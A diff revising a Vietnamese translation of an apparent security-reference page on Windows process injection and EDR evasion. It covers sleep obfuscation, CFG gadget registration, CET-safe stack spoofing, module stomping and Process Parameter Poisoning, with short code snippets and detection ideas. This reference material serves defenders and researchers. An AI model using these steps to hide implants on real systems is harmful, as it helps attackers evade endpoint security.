-- Chuỗi điển hình (x64): đặt image thành `PAGE_READWRITE` → mã hóa RC4 bằng `advapi32!SystemFunction032` trên toàn bộ image đã map → thực hiện thao tác chờ blocking → giải mã RC4 → **khôi phục quyền theo từng section** bằng cách duyệt các section PE → báo hiệu hoàn tất.
-- `RtlCaptureContext` cung cấp một `CONTEXT` mẫu; sao chép nó thành nhiều frame và đặt các thanh ghi (`Rip/Rcx/Rdx/R8/R9`) để gọi từng bước.
+- Dùng `CreateTimerQueueTimer` để lên lịch một chuỗi callback gọi `NtContinue` với các khung `CONTEXT` được tạo sẵn.
+- Chuỗi điển hình (x64): đặt ảnh thành `PAGE_READWRITE` → mã hóa RC4 bằng `advapi32!SystemFunction032` trên toàn bộ ảnh được ánh xạ → thực hiện chờ chặn → giải mã RC4 → **khôi phục quyền theo từng section** bằng cách duyệt các section PE → báo hiệu hoàn tất.
+- `RtlCaptureContext` cung cấp một mẫu `CONTEXT`; sao chép mẫu này thành nhiều khung và đặt các thanh ghi (`Rip/Rcx/Rdx/R8/R9`) để gọi từng bước.
 
-Chi tiết vận hành: trả về “success” cho các lần chờ dài (ví dụ: `WAIT_OBJECT_0`) để caller tiếp tục trong khi image đang được che. Mẫu này ẩn module khỏi scanner trong các khoảng nhàn rỗi và tránh dấu hiệu đặc trưng của việc “vá `Sleep()`”.
+Chi tiết vận hành: trả về “thành công” cho các lần chờ dài (ví dụ: `WAIT_OBJECT_0`) để bên gọi tiếp tục trong khi ảnh đang được che giấu. Mẫu này ẩn mô-đun khỏi các trình quét trong những khoảng thời gian nhàn rỗi và tránh dấu hiệu đặc trưng “`Sleep()` bị vá” kinh điển.
 
 Ý tưởng phát hiện (dựa trên telemetry)
-- Các đợt callback `CreateTimerQueueTimer` có đích trỏ đến `NtContinue`.
-- `advapi32!SystemFunction032` được dùng trên các buffer liên tục lớn cỡ image.
-- `VirtualProtect` trên vùng lớn, sau đó khôi phục quyền tùy chỉnh theo từng section.
+- Các đợt callback `CreateTimerQueueTimer` trỏ đến `NtContinue`.
+- `advapi32!SystemFunction032` được dùng trên các bộ đệm lớn, liên tục, có kích thước bằng ảnh.
+- `VirtualProtect` trên phạm vi lớn, sau đó khôi phục quyền tùy chỉnh theo từng section.
 
-### Đăng ký CFG lúc runtime cho các gadget sleep-obfuscation
+### <span class="translation-source-anchor" id="runtime-cfg-registration-for-sleep-obfuscation-gadgets"></span>Đăng ký CFG lúc chạy cho các gadget làm rối trạng thái ngủ
 
-Trên các mục tiêu bật CFG, lần nhảy gián tiếp đầu tiên vào gadget giữa hàm như `jmp [rbx]` hoặc `jmp rdi` thường làm tiến trình crash với `STATUS_STACK_BUFFER_OVERRUN`, vì gadget không có trong metadata CFG của module. Để duy trì các chuỗi kiểu Ekko/Kraken trong tiến trình được harden:<sup>[[30]](#references)</sup>
+Trên các mục tiêu bật CFG, cú nhảy gián tiếp đầu tiên vào một gadget giữa hàm như `jmp [rbx]` hoặc `jmp rdi` thường sẽ khiến tiến trình gặp sự cố với `STATUS_STACK_BUFFER_OVERRUN` vì gadget không có trong siêu dữ liệu CFG của mô-đun. Để duy trì các chuỗi kiểu Ekko/Kraken bên trong các tiến trình được tăng cường bảo vệ:<sup>[[30]](#references)</sup>
 
-- Đăng ký mọi đích gián tiếp mà chuỗi sử dụng bằng `NtSetInformationVirtualMemory(..., VmCfgCallTargetInformation, ...)` và các entry `CFG_CALL_TARGET_VALID`.
-- Với địa chỉ bên trong image đã nạp (`ntdll`, `kernel32`, `advapi32`), `MEMORY_RANGE_ENTRY` phải bắt đầu tại **image base** và bao phủ **toàn bộ kích thước image**.
-- Với vùng được map thủ công/PIC/stomp, thay vào đó hãy dùng **allocation base** và kích thước allocation.
-- Đánh dấu không chỉ dispatch gadget mà cả các export được gọi gián tiếp (`NtContinue`, `SystemFunction032`, `VirtualProtect`, `GetThreadContext`, `SetThreadContext`, các wait/event syscall) và mọi section thực thi do attacker kiểm soát sẽ trở thành đích gián tiếp.
+- Đăng ký mọi đích gián tiếp mà chuỗi sử dụng với `NtSetInformationVirtualMemory(..., VmCfgCallTargetInformation, ...)` và các mục `CFG_CALL_TARGET_VALID`.
+- Đối với địa chỉ bên trong các ảnh đã tải (`ntdll`, `kernel32`, `advapi32`), `MEMORY_RANGE_ENTRY` phải bắt đầu tại **địa chỉ cơ sở của ảnh** và bao phủ **toàn bộ kích thước ảnh**.
+- Đối với các vùng được ánh xạ thủ công/PIC/bị ghi đè, hãy dùng **địa chỉ cơ sở của vùng cấp phát** và kích thước cấp phát.
+- Đánh dấu không chỉ gadget điều phối mà cả các hàm xuất được tiếp cận gián tiếp (`NtContinue`, `SystemFunction032`, `VirtualProtect`, `GetThreadContext`, `SetThreadContext`, các syscall chờ/sự kiện) và mọi section thực thi do kẻ tấn công kiểm soát sẽ trở thành đích gián tiếp.
 
-Cách này biến các chuỗi sleep kiểu ROP/JOP từ “chỉ hoạt động trong tiến trình không có CFG” thành primitive có thể tái sử dụng cho `explorer.exe`, trình duyệt, `svchost.exe` và các endpoint khác được biên dịch với `/guard:cf`.
+Điều này biến các chuỗi ngủ kiểu ROP/JOP từ “chỉ hoạt động trong các tiến trình không bật CFG” thành một primitive có thể tái sử dụng cho `explorer.exe`, trình duyệt, `svchost.exe` và các điểm cuối khác được biên dịch với `/guard:cf`.
 
-### Giả mạo stack an toàn với CET cho các thread đang ngủ
+### <span class="translation-source-anchor" id="cet-safe-stack-spoofing-for-sleeping-threads"></span>Giả mạo ngăn xếp an toàn với CET cho các luồng ở trạng thái ngủ
 
-Thay thế toàn bộ `CONTEXT` dễ gây chú ý và có thể lỗi trên hệ thống CET Shadow Stack vì `Rip` giả mạo vẫn phải khớp với shadow stack phần cứng. Mẫu che giấu khi ngủ an toàn hơn là:<sup>[[30]](#references)</sup>
+Thay thế toàn bộ `CONTEXT` dễ bị phát hiện và có thể gây lỗi trên các hệ thống CET Shadow Stack vì `Rip` bị giả mạo vẫn phải khớp với ngăn xếp bóng phần cứng. Một mẫu che giấu trạng thái ngủ an toàn hơn là:<sup>[[30]](#references)</sup>
 
-- Chọn một thread khác trong cùng tiến trình và đọc giới hạn stack `NT_TIB` / TEB của nó (`StackBase`, `StackLimit`) qua `NtQueryInformationThread`.
-- Sao lưu TEB/TIB thật của thread hiện tại.
-- Chụp context thật của thread đang ngủ bằng `GetThreadContext`.
-- Chỉ sao chép `Rip` thật vào context giả mạo, giữ nguyên `Rsp`/trạng thái stack đã giả mạo.
-- Trong khoảng thời gian ngủ, sao chép `NT_TIB` của thread giả mạo vào TEB hiện tại để stack walker unwind bên trong một vùng stack hợp lệ.
-- Sau khi thao tác chờ kết thúc, khôi phục TIB và thread context ban đầu.
+- Chọn một luồng khác trong cùng tiến trình và đọc giới hạn ngăn xếp `NT_TIB` / TEB của luồng đó (`StackBase`, `StackLimit`) thông qua `NtQueryInformationThread`.
+- Sao lưu TEB/TIB thực của luồng hiện tại.
+- Thu thập ngữ cảnh ngủ thực tế bằng `GetThreadContext`.
+- Chỉ sao chép **duy nhất** `Rip` thực tế vào ngữ cảnh giả mạo, giữ nguyên trạng thái `Rsp`/ngăn xếp đã giả mạo.
+- Trong khoảng thời gian ngủ, sao chép `NT_TIB` của luồng giả mạo vào TEB hiện tại để trình duyệt ngăn xếp tháo ngăn xếp trong phạm vi ngăn xếp hợp lệ.
+- Sau khi chờ xong, khôi phục TIB và ngữ cảnh luồng ban đầu.
 
-Cách này giữ instruction pointer nhất quán với CET, đồng thời đánh lừa stack walker của EDR vốn tin metadata stack trong TEB để xác thực quá trình unwind.
+Cách này duy trì con trỏ lệnh nhất quán với CET, đồng thời đánh lừa các trình duyệt ngăn xếp của EDR vốn dựa vào siêu dữ liệu ngăn xếp trong TEB để xác thực quá trình tháo ngăn xếp.
 
-### Phương án thay thế dùng APC: Kraken Mask
+### <span class="translation-source-anchor" id="apc-based-alternative-kraken-mask"></span>Phương án thay thế dựa trên APC: Kraken Mask
 
-Nếu dispatch qua timer-queue quá dễ bị nhận diện, có thể thực hiện cùng chuỗi ngủ-mã hóa-giả mạo-khôi phục từ một helper thread đang bị suspend, dùng APC đã xếp hàng:<sup>[[27]](#references)</sup>
+Nếu cơ chế điều phối hàng đợi bộ định thời quá dễ bị nhận diện qua chữ ký, có thể thực hiện cùng chuỗi ngủ-mã hóa-giả mạo-khôi phục từ một luồng trợ giúp đang bị tạm dừng bằng APC được xếp hàng:<sup>[[27]](#references)</sup>
 
-- Tạo helper thread với `NtTestAlert` làm entrypoint.
-- Xếp hàng các frame `CONTEXT`/APC đã chuẩn bị bằng `NtQueueApcThread` và xử lý chúng bằng `NtAlertResumeThread`.
-- Lưu trạng thái chuỗi trên heap thay vì stack của helper để tránh làm cạn stack mặc định 64 KB của thread.
-- Dùng `NtSignalAndWaitForSingleObject` để báo hiệu event bắt đầu và chặn nguyên tử.
-- Suspend main thread trước khi khôi phục TIB/context (`NtSuspendThread` → khôi phục → `NtResumeThread`) để giảm khoảng thời gian race mà scanner có thể bắt gặp stack mới chỉ được khôi phục một phần.
+- Tạo một luồng trợ giúp với `NtTestAlert` làm điểm vào.
+- Xếp hàng các khung `CONTEXT`/APC đã chuẩn bị bằng `NtQueueApcThread` và xử lý hết chúng bằng `NtAlertResumeThread`.
+- Lưu trạng thái chuỗi trên heap thay vì ngăn xếp của luồng trợ giúp để tránh làm cạn ngăn xếp luồng mặc định 64 KB.
+- Dùng `NtSignalAndWaitForSingleObject` để phát tín hiệu sự kiện bắt đầu và chặn một cách nguyên tử.
+- Tạm dừng luồng chính trước khi khôi phục TIB/ngữ cảnh (`NtSuspendThread` → khôi phục → `NtResumeThread`) để thu hẹp khoảng thời gian tranh chấp mà trình quét có thể bắt gặp ngăn xếp mới được khôi phục một phần.
 
-Cách này thay dấu hiệu `CreateTimerQueueTimer` + `NtContinue` bằng dấu hiệu helper-thread/APC, đồng thời giữ nguyên mục tiêu che bằng RC4 và giả mạo stack.
+Cách này thay chữ ký `CreateTimerQueueTimer` + `NtContinue` bằng chữ ký luồng trợ giúp/APC, đồng thời vẫn giữ các mục tiêu che giấu bằng RC4 và giả mạo ngăn xếp.
 
 Ý tưởng phát hiện bổ sung
-- `NtSetInformationVirtualMemory` với `VmCfgCallTargetInformation` ngay trước khi ngủ, chờ hoặc dispatch APC.
-- `GetThreadContext`/`SetThreadContext` được gọi quanh `WaitForSingleObject(Ex)`, `NtWaitForSingleObject`, `NtSignalAndWaitForSingleObject` hoặc `ConnectNamedPipe`.
-- `NtQueryInformationThread` theo sau bởi các lần ghi trực tiếp vào giới hạn stack TEB/TIB của thread hiện tại.
-- Chuỗi `NtQueueApcThread`/`NtAlertResumeThread` gián tiếp gọi `SystemFunction032`, `VirtualProtect` hoặc các helper khôi phục quyền section.
-- Lặp lại các chữ ký gadget ngắn như `FF 23` (`jmp [rbx]`) hoặc `FF E7` (`jmp rdi`) làm pivot dispatch bên trong module đã ký.
+- Gọi `NtSetInformationVirtualMemory` với `VmCfgCallTargetInformation` ngay trước khi ngủ, chờ hoặc điều phối APC.
+- Dùng `GetThreadContext`/`SetThreadContext` bao quanh `WaitForSingleObject(Ex)`, `NtWaitForSingleObject`, `NtSignalAndWaitForSingleObject` hoặc `ConnectNamedPipe`.
+- Gọi `NtQueryInformationThread`, rồi ghi trực tiếp vào các giới hạn ngăn xếp TEB/TIB của luồng hiện tại.
+- Các chuỗi `NtQueueApcThread`/`NtAlertResumeThread` gián tiếp gọi đến `SystemFunction032`, `VirtualProtect` hoặc các hàm trợ giúp khôi phục quyền truy cập của phân đoạn.
+- Lặp đi lặp lại việc dùng các chữ ký gadget ngắn như `FF 23` (`jmp [rbx]`) hoặc `FF E7` (`jmp rdi`) làm điểm chuyển hướng điều phối bên trong các mô-đun đã ký.
 
 
-## Precision Module Stomping
+## <span class="translation-source-anchor" id="precision-module-stomping"></span>Ghi đè mô-đun chính xác
 
-Module stomping thực thi payload từ **section `.text` của một DLL đã được map bên trong tiến trình mục tiêu** thay vì cấp phát bộ nhớ thực thi riêng dễ nhận diện hoặc nạp một DLL hy sinh mới. Mục tiêu ghi đè nên là một **image đã nạp và được hỗ trợ bởi file trên đĩa**, có vùng code đủ để chứa payload mà không làm hỏng các đường thực thi mà tiến trình vẫn cần.<sup>[[1]](#references)[[2]](#references)</sup>
+Kỹ thuật ghi đè mô-đun thực thi payload từ **phần `.text` của một DLL đã được ánh xạ trong tiến trình đích** , thay vì cấp phát vùng nhớ thực thi riêng dễ bị chú ý hoặc tải một DLL hy sinh mới. Đích ghi đè nên là một **ảnh đã tải, được hỗ trợ bởi tệp trên đĩa** , có vùng mã đủ để chứa payload mà không làm hỏng các đường dẫn mã mà tiến trình vẫn cần.<sup>[[1]](#references)[[2]](#references)</sup>
 
-### Chọn mục tiêu đáng tin cậy
+### <span class="translation-source-anchor" id="reliable-target-selection"></span>Lựa chọn mục tiêu đáng tin cậy
 
-Stomping ngây thơ vào các module phổ biến như `uxtheme.dll` hoặc `comctl32.dll` rất mong manh: DLL có thể chưa được nạp trong tiến trình từ xa, còn vùng code quá nhỏ có thể làm tiến trình crash. Quy trình đáng tin cậy hơn:
+Ghi đè một cách ngây thơ lên các mô-đun phổ biến như `uxtheme.dll` hoặc `comctl32.dll` rất mong manh: DLL có thể chưa được tải vào tiến trình từ xa, còn vùng mã quá nhỏ sẽ khiến tiến trình gặp sự cố. Quy trình đáng tin cậy hơn là:
 
-1. Liệt kê các module của tiến trình mục tiêu và giữ danh sách include **chỉ gồm tên** các DLL đã được nạp.
-2. Build payload trước và ghi lại **kích thước chính xác theo byte**.
-3. Quét các DLL ứng viên trên đĩa và so sánh **`.text` `Misc_VirtualSize`** của section PE với kích thước payload. Thông số này quan trọng hơn kích thước file vì nó phản ánh kích thước của section thực thi **khi được map vào bộ nhớ**.
-4. Parse **Export Address Table (EAT)** và chọn RVA của một hàm export làm offset bắt đầu stomp.
-5. Tính **phạm vi ảnh hưởng**: nếu payload vượt quá ranh giới của hàm được chọn, nó sẽ ghi đè các export liền kề được bố trí phía sau trong bộ nhớ.
+1. Liệt kê các mô-đun của tiến trình đích và lập **danh sách chỉ gồm tên** các DLL đã được tải.
+2. Trước tiên, hãy tạo payload và ghi lại **kích thước chính xác tính bằng byte** của nó.
+3. Quét các DLL tiềm năng trên đĩa và so sánh **`.text` `Misc_VirtualSize`** của phần PE với kích thước payload. Điều này quan trọng hơn kích thước tệp vì nó phản ánh kích thước của phần thực thi **khi được ánh xạ vào bộ nhớ**.
+4. Phân tích **Bảng địa chỉ xuất (EAT)** và chọn RVA của một hàm được xuất làm độ lệch bắt đầu stomp.
+5. Tính **phạm vi ảnh hưởng**: nếu payload vượt quá ranh giới của hàm được chọn, nó sẽ ghi đè các mục xuất liền kề được bố trí phía sau hàm đó trong bộ nhớ.
 
-Các helper recon/chọn mục tiêu thường thấy ngoài thực tế:
+Các công cụ hỗ trợ trinh sát/lựa chọn thường gặp ngoài thực tế:
 
 ```cmd
 list-process-dlls.exe -p <PID> -n -o c:\payloads\modules.txt
@@ -1374,50 +1374,50 @@ python blast-radius.py -f <dll_path> -fnc <export_name> -s <payload_size>
 ```
 
 Ghi chú vận hành
-- Ưu tiên các DLL **đã được tải** trong tiến trình từ xa để tránh telemetry do `LoadLibrary`/tải image bất ngờ tạo ra.
-- Ưu tiên các export mà ứng dụng đích hiếm khi thực thi; nếu không, các luồng thực thi thông thường có thể chạm vào những byte đã bị stomp trước hoặc sau khi tạo thread.
-- Implant lớn thường cần đổi cách nhúng shellcode từ string literal sang **byte-array/braced initializer** để toàn bộ buffer được biểu diễn chính xác trong mã nguồn injector.
+- Ưu tiên các DLL **đã được tải** trong tiến trình từ xa để tránh dấu hiệu giám sát do `LoadLibrary`/tải ảnh bất ngờ.
+- Ưu tiên các hàm xuất mà ứng dụng đích hiếm khi thực thi; nếu không, các luồng mã thông thường có thể đi qua những byte đã bị stomp trước hoặc sau khi tạo luồng.
+- Các implant lớn thường cần chuyển cách nhúng shellcode từ chuỗi literal sang **mảng byte/khởi tạo bằng dấu ngoặc nhọn** để biểu diễn chính xác toàn bộ bộ đệm trong mã nguồn injector.
 
 Ý tưởng phát hiện
-- Ghi từ xa vào các trang thực thi được ánh xạ từ image (`MEM_IMAGE`, `PAGE_EXECUTE*`) thay vì các vùng cấp phát RWX/RX riêng tư phổ biến hơn.
-- Các entry point của export có byte trong bộ nhớ không còn khớp với file backing trên đĩa.
-- Thread từ xa hoặc các lần chuyển hướng context bắt đầu thực thi bên trong một export DLL hợp lệ có những byte đầu vừa bị sửa đổi.
-- Các chuỗi `VirtualProtect(Ex)` / `WriteProcessMemory` đáng ngờ nhắm vào các trang `.text` của DLL, sau đó là tạo thread.
+- Ghi từ xa vào **các trang thực thi được hỗ trợ bởi ảnh** (`MEM_IMAGE`, `PAGE_EXECUTE*`) thay vì các vùng cấp phát riêng tư RWX/RX phổ biến hơn.
+- Các điểm vào hàm xuất có byte trong bộ nhớ không còn khớp với tệp nền trên đĩa.
+- Luồng từ xa hoặc các chuyển hướng ngữ cảnh bắt đầu thực thi bên trong một hàm xuất DLL hợp lệ mà những byte đầu tiên vừa bị sửa đổi.
+- Các chuỗi `VirtualProtect(Ex)` / `WriteProcessMemory` đáng ngờ nhắm vào các trang `.text` của DLL, sau đó là tạo luồng.
 
-## Process Parameter Poisoning (P3)
+## <span class="translation-source-anchor" id="process-parameter-poisoning-p3"></span>Đầu độc tham số tiến trình (P3)
 
-Process Parameter Poisoning (P3) là một kỹ thuật **process-injection / EDR-evasion** tránh đường ghi từ xa kinh điển (`VirtualAllocEx` + `WriteProcessMemory`). Thay vì sao chép byte vào một tiến trình đích đang chạy, kỹ thuật này lợi dụng việc Windows **sao chép các tham số khởi động được chọn của `CreateProcessW` vào tiến trình con** và lưu chúng bên trong `PEB->ProcessParameters` (`RTL_USER_PROCESS_PARAMETERS`).<sup>[[28]](#references)[[29]](#references)</sup>
+Đầu độc tham số tiến trình (P3) là một kỹ thuật **tiêm mã vào tiến trình / né tránh EDR** , tránh đường ghi từ xa kinh điển (`VirtualAllocEx` + `WriteProcessMemory`). Thay vì sao chép byte vào một tiến trình đích đang chạy, kỹ thuật này lợi dụng việc Windows **sao chép các tham số khởi động `CreateProcessW` được chọn vào tiến trình con** và lưu chúng bên trong `PEB->ProcessParameters` (`RTL_USER_PROCESS_PARAMETERS`).<sup>[[28]](#references)[[29]](#references)</sup>
 
-### Các carrier có thể bị đầu độc được `CreateProcessW` sao chép
+### <span class="translation-source-anchor" id="poisonable-carriers-copied-by-createprocessw"></span>Các vùng mang dữ liệu có thể đầu độc được sao chép bởi `CreateProcessW`
 
-Các carrier hữu ích gồm:
+Các vùng mang dữ liệu hữu ích gồm:
 
 - `lpCommandLine` → `RTL_USER_PROCESS_PARAMETERS.CommandLine`
-- `lpEnvironment` (với `CREATE_UNICODE_ENVIRONMENT`) → `RTL_USER_PROCESS_PARAMETERS.Environment`
+- `lpEnvironment` (kèm `CREATE_UNICODE_ENVIRONMENT`) → `RTL_USER_PROCESS_PARAMETERS.Environment`
 - `STARTUPINFO.lpReserved` → `RTL_USER_PROCESS_PARAMETERS.ShellInfo`
 
-Các giới hạn thực tế của carrier:
+Các giới hạn thực tế của vùng mang dữ liệu:
 
-- `lpCommandLine` phải trỏ đến **bộ nhớ có thể ghi** để `CreateProcessW` sử dụng và bị giới hạn tối đa **32,767 ký tự Unicode**, tính cả ký tự null kết thúc.
+- `lpCommandLine` phải trỏ đến **bộ nhớ có thể ghi** đối với `CreateProcessW`, và bị giới hạn ở **32.767 ký tự Unicode** , tính cả ký tự kết thúc null.
 - `lpEnvironment` phải là một khối môi trường Unicode gồm các chuỗi `NAME=VALUE\0` liên tiếp, kết thúc bằng một `\0` bổ sung.
-- `lpReserved` chính thức được dành riêng, vì vậy ánh xạ `ShellInfo` nên được xem là chi tiết triển khai chứ không phải một hợp đồng ổn định được tài liệu hóa.
+- `lpReserved` được dành riêng chính thức, vì vậy ánh xạ `ShellInfo` nên được xem là chi tiết triển khai chứ không phải một giao ước ổn định được tài liệu hóa.
 
-Cách này biến việc tạo tiến trình thông thường thành **primitive truyền payload**. Operator tạo tiến trình con với dữ liệu khởi động do attacker kiểm soát và để Windows thực hiện việc sao chép liên tiến trình.
+Điều này biến quá trình tạo tiến trình thông thường thành **cơ chế truyền tải payload**. Người vận hành tạo tiến trình con với dữ liệu khởi động do kẻ tấn công kiểm soát và để Windows thực hiện thao tác sao chép liên tiến trình.
 
-### Luồng tra cứu từ xa không dùng API ghi từ xa
+### <span class="translation-source-anchor" id="remote-lookup-flow-without-remote-write-apis"></span>Luồng tra cứu từ xa không dùng API ghi từ xa
 
-Sau khi tiến trình con được tạo, hãy tìm buffer đã sao chép bằng các primitive **chỉ đọc**:
+Sau khi tiến trình con được tạo, xác định vị trí bộ đệm đã sao chép bằng các primitive **chỉ đọc** :
 
 1. `NtQueryInformationProcess(ProcessBasicInformation)` → lấy `PROCESS_BASIC_INFORMATION.PebBaseAddress`
 2. Đọc `PEB` từ xa
-3. Theo `PEB.ProcessParameters`
+3. Theo con trỏ `PEB.ProcessParameters`
 4. Đọc `RTL_USER_PROCESS_PARAMETERS`
 5. Dùng con trỏ đã chọn:
    - `parameters.CommandLine.Buffer`
    - `parameters.Environment`
    - `parameters.ShellInfo.Buffer`
 
-Luồng tối thiểu:
+Luồng tối giản:
 
 ```c
 NtQueryInformationProcess(hProcess, ProcessBasicInformation, &pbi, sizeof(pbi), &retLen);
@@ -1426,27 +1426,27 @@ NtReadVirtualMemoryEx(hProcess, peb.ProcessParameters, &params, sizeof(params), 
 // params.CommandLine.Buffer / params.Environment / params.ShellInfo.Buffer
 ```
 
-### Thực thi vùng đệm tham số đã sao chép
+### <span class="translation-source-anchor" id="executing-the-copied-parameter-buffer"></span>Thực thi bộ đệm tham số đã sao chép
 
-Vùng tham số đã sao chép thường có quyền `RW`, không thể thực thi. Một P3 chain phổ biến gồm:
+Vùng tham số đã sao chép thường có quyền `RW`, không có quyền thực thi. Chuỗi P3 phổ biến là:
 
-1. Tạo tiến trình bình thường (không ở trạng thái tạm dừng)
-2. Cho phép trang tham số được chọn thực thi bằng `NtProtectVirtualMemory` / `VirtualProtectEx`
-3. Tái sử dụng handle của main thread đã được trả về trong `PROCESS_INFORMATION`
+1. Tạo tiến trình theo cách thông thường (không tạm dừng)
+2. Đặt trang tham số đã chọn thành có quyền thực thi bằng `NtProtectVirtualMemory` / `VirtualProtectEx`
+3. Tái sử dụng handle luồng chính đã được trả về trong `PROCESS_INFORMATION`
 4. Chuyển hướng thực thi bằng `NtSetContextThread` (`CONTEXT_CONTROL`, ghi đè `RIP`)
 
-Không giống các quy trình thread hijacking cổ điển, cách này **không yêu cầu** `SuspendThread` / `ResumeThread`; có thể thay đổi context trực tiếp trên handle của main thread được trả về.
+Không giống các quy trình chiếm quyền luồng cổ điển, cách này **không yêu cầu** `SuspendThread` / `ResumeThread`; có thể thay đổi ngữ cảnh trực tiếp trên handle luồng chính được trả về.
 
-Cách này tránh một số API thường bị theo dõi để phát hiện injection:
+Cách này tránh một số API thường được giám sát để phát hiện việc tiêm mã:
 
 - `VirtualAllocEx` / `NtAllocateVirtualMemory(Ex)`
 - `WriteProcessMemory` / `NtWriteVirtualMemory`
 - `CreateRemoteThread` / `NtCreateThreadEx`
-- thường cả `SuspendThread` / `ResumeThread`
+- thường còn có cả `SuspendThread` / `ResumeThread`
 
-### Giới hạn byte null và shellcode theo giai đoạn
+### <span class="translation-source-anchor" id="null-byte-limitation-and-staged-shellcode"></span>Giới hạn byte null và shellcode theo giai đoạn
 
-Cả ba carrier đều là **dữ liệu dạng chuỗi hoặc tương tự chuỗi**, nên payload thô có chứa `0x00` sẽ bị cắt cụt trong quá trình truyền. Một cách khắc phục thiết thực là dùng **first stage không chứa byte null** để tái tạo các hằng số khi chạy, sau đó nạp một second stage bất kỳ.
+Cả ba vật mang đều là **dữ liệu chuỗi hoặc dạng chuỗi**, vì vậy payload thô chứa `0x00` sẽ bị cắt cụt trong quá trình truyền. Một cách khắc phục thực tế là dùng **giai đoạn đầu không có byte null** , tái tạo các hằng số trong lúc chạy rồi nạp một giai đoạn thứ hai bất kỳ.
 
 Một mẫu đơn giản là tổng hợp hằng số dựa trên XOR:
 
@@ -1456,82 +1456,82 @@ mov r15, XOR_B
 xor rax, r15 ; result = desired value, without embedding 0x00 bytes
 ```
 
-Điều này cho phép stage đầu tiên tạo chuỗi trên stack, đối số API, đường dẫn DLL hoặc bộ nạp shellcode stage thứ hai mà không nhúng byte null vào tham số được truyền.
+Nhờ đó, giai đoạn đầu có thể tạo các chuỗi trên stack, đối số API, đường dẫn DLL hoặc trình nạp shellcode giai đoạn hai mà không nhúng byte null vào tham số được truyền.
 
-### Các lời gọi API dựa trên stack từ stage đầu tiên
+### <span class="translation-source-anchor" id="stack-based-api-calls-from-the-first-stage"></span>Các lệnh gọi API dựa trên stack từ giai đoạn đầu
 
-Khi stage đầu tiên cần gọi các API như `LoadLibraryA`, nó có thể:
+Khi giai đoạn đầu tiên cần gọi các API như `LoadLibraryA`, nó có thể:
 
-- đẩy chuỗi/buffer lên stack của tiến trình đích
-- dành **32 byte shadow space x64**
-- đặt `RCX`, `RDX`, `R8`, `R9` thành hằng số hoặc con trỏ tương đối với `RSP`
-- giữ `RSP` **căn chỉnh 16 byte** trước khi gọi
+- đẩy chuỗi/bộ đệm lên ngăn xếp của tiến trình đích
+- dành chỗ cho **vùng shadow 32 byte trên x64**
+- đặt `RCX`, `RDX`, `R8`, `R9` thành các hằng số hoặc con trỏ tương đối với `RSP`
+- giữ `RSP` **căn chỉnh theo biên 16 byte** trước khi gọi
 
-Sau đó, có thể sao chép stage thứ hai từ stack vào vùng cấp phát `PAGE_READWRITE`, đổi quyền thành `PAGE_EXECUTE_READ` bằng `VirtualProtect` rồi nhảy đến đó, tránh cấp phát RWX trực tiếp.
+Sau đó, có thể sao chép giai đoạn thứ hai từ ngăn xếp vào vùng cấp phát `PAGE_READWRITE`, chuyển quyền bảo vệ thành `PAGE_EXECUTE_READ` bằng `VirtualProtect` rồi nhảy đến đó, tránh cấp phát trực tiếp vùng RWX.
 
-### Ý tưởng phát hiện
+### <span class="translation-source-anchor" id="detection-ideas"></span>Ý tưởng phát hiện
 
-Các cơ hội săn tìm đáng chú ý mà tác giả đề cập:
+Các cơ hội phát hiện hữu ích được các tác giả đề cập:
 
-- `VirtualProtectEx` / `NtProtectVirtualMemory` chuyển các trang tham số tiến trình thành trang có quyền thực thi
-- thay đổi quyền bảo vệ đó, tiếp theo là `SetThreadContext` / `NtSetContextThread`
+- `VirtualProtectEx` / `NtProtectVirtualMemory` khiến **các trang tham số tiến trình có quyền thực thi**
+- thay đổi quyền bảo vệ đó rồi gọi `SetThreadContext` / `NtSetContextThread`
 - đọc từ xa `PEB`, sau đó là `RTL_USER_PROCESS_PARAMETERS`
 - các giá trị `lpCommandLine`, `lpEnvironment` hoặc `STARTUPINFO.lpReserved` dài bất thường / có entropy cao trong lúc tạo tiến trình
 
-### Ghi chú
+### <span class="translation-source-anchor" id="notes"></span>Ghi chú
 
-- P3 là một **thủ thuật truyền dữ liệu giữa các tiến trình**, bản thân nó không phải primitive thực thi hoàn chỉnh: tham số được sao chép vẫn cần được đổi quyền để thực thi và cần có phương thức chuyển hướng thực thi.
-- Các tác giả đã cân nhắc `RtlCreateProcessReflection` / Dirty Vanity nhưng bác bỏ vì bên trong chúng sử dụng các primitive đáng ngờ như `NtWriteVirtualMemory` và `NtCreateThreadEx`.
+- P3 là một **mánh chuyển dữ liệu giữa các tiến trình**, chứ bản thân nó không phải là một cơ chế thực thi hoàn chỉnh: tham số được sao chép vẫn cần được đổi quyền sang thực thi và cần một phương thức chuyển hướng thực thi.
+- Các tác giả đã cân nhắc `RtlCreateProcessReflection` / Dirty Vanity nhưng loại bỏ vì bên trong nó gọi đến các primitive đáng ngờ như `NtWriteVirtualMemory` và `NtCreateThreadEx`.
 
-Để chuyển payload vào một tiến trình Windows **đang tồn tại** thông qua mô tả luồng, sau đó chiếm quyền địa chỉ trả về của luồng đang chờ, xem [Thread Name-Calling and Waiting Thread Hijacking](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
+Để chuyển payload vào một tiến trình Windows **đang tồn tại** thông qua mô tả luồng, rồi chiếm quyền điều khiển địa chỉ trả về của luồng đang chờ, xem [Đặt tên luồng để gọi và chiếm quyền điều khiển luồng đang chờ](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
 
-## Tiêm mã qua pipe STDIN của console
+## <span class="translation-source-anchor" id="console-stdin-pipe-injection"></span>Tiêm qua pipe STDIN của console
 
-Một tiến trình con console tương tác cũng có thể được dùng làm **primitive truyền payload**. Injector chuyển hướng đầu vào chuẩn của tiến trình con đến một pipe rồi gửi marker kèm shellcode. Sau khi chương trình console đọc dữ liệu vào vùng nhớ riêng của nó, injector tìm buffer đó, cấp quyền thực thi cho vùng nhớ và chuyển hướng một luồng của tiến trình con đến đó. Cách này tránh `VirtualAllocEx` và `WriteProcessMemory`, nhưng vẫn là tiêm tiến trình chứ không phải một EDR bypass tổng quát.<sup>[[41]](#references)</sup>
